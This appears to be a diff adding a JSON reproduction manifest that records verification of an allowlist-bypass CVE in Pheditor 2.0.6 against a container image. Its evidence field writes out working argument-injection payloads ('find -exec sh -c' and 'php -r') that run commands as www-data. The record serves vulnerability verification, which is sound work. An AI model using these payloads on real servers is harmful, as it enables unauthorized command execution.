@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "pheditor",
+  "version": "2.0.6",
+  "image": {
+    "tag": "pheditor:2.0.6",
+    "digest": "sha256:9b1f41420f9c241b4539062d9adb51110911e580ef9f54a16f429bfeb316d0f1",
+    "role": "repro",
+    "tar_sha256": "e5f7040994da621bf660eaabd057b6c816529b8cd91fd5ad4f386dd2b151e2da",
+    "tar_bytes": 221436928
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-97391",
+      "title": "Pheditor 2.0.6 terminal command-allowlist bypass via argument injection (find -exec / php -r) -> arbitrary command execution as www-data (CWE-88/CWE-78)",
+      "verdict": "PASS",
+      "evidence": "Pheditor 2.0.6 terminal allowlist bypass via argument injection: 'find . -maxdepth 0 -exec sh -c 'id' {} +' returned uid=33(www-data) as www-data; 'find . -maxdepth 0 -exec echo RV-55aad53ee6bcc36ba5f1540c {} +' echoed the run nonce; 'php -r' also executes id; 2.0.7 control rejects both payloads while ls still works; negative controls: unauth 403, 'id' and 'ls; id' rejected",
+      "poc": "poc/cve-2026-97391.py",
+      "pcap": "evidence/CVE-2026-97391.pcap",
+      "report": "REPORT-CVE-2026-97391.md",
+      "verified_on": "sha256:9b1f41420f9c241b4539062d9adb51110911e580ef9f54a16f429bfeb316d0f1",
+      "verified_at": "2026-12-22T19:20:30Z",
+      "nonce": "RV-55aad53ee6bcc36ba5f1540c",
+      "pcap_sha256": "70e2b03872719d3564e4d93a0cc623845962c7f766ffc5f97d5dbffe901c5335",
+      "pcap_packets": 136
+    }
+  ]
+}
